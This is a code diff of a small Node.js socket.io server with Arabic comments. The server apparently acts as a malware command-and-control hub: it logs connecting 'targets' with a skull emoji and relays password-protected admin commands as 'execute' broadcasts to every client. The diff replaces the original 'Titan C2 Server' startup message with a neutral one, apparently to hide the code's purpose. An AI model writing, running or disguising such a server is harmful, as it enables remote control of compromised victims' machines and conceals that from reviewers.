@@ -4,9 +4,10 @@ const http = require('http').createServer(app);
 const io = require('socket.io')(http);
 const path = require('path');
 
+// جعل فولدر public متاحاً للوصول عبر الإنترنت
 app.use(express.static('public'));
 
-// صفحة الأدمن للتحكم
+// مسار صفحة التحكم للأدمن
 app.get('/admin-panel', (req, res) => {
     res.sendFile(path.join(__dirname, 'public/admin.html'));
 });
@@ -14,8 +15,9 @@ app.get('/admin-panel', (req, res) => {
 io.on('connection', (socket) => {
     console.log('Target Active! 💀 ID: ' + socket.id);
 
-    // استقبال الأوامر من صفحة الأدمن بشرط الباسورد
+    // استقبال الأوامر من صفحة الأدمن
     socket.on('admin_command', (data) => {
+        // التحقق من الباسورد الخاص بك
         if (data.pass === '15102009') {
             io.emit('execute', { action: data.action });
             console.log('Order Executed: ' + data.action);
@@ -29,8 +31,8 @@ io.on('connection', (socket) => {
     });
 });
 
-// تعديل البورت ليعمل على الاستضافات السحابية
+// التشغيل على البورت المناسب للاستضافة
 const PORT = process.env.PORT || 3000;
 http.listen(PORT, () => { 
-    console.log('Titan C2 Server is Live on Port: ' + PORT); 
+    console.log('Server is running on port: ' + PORT); 
 });
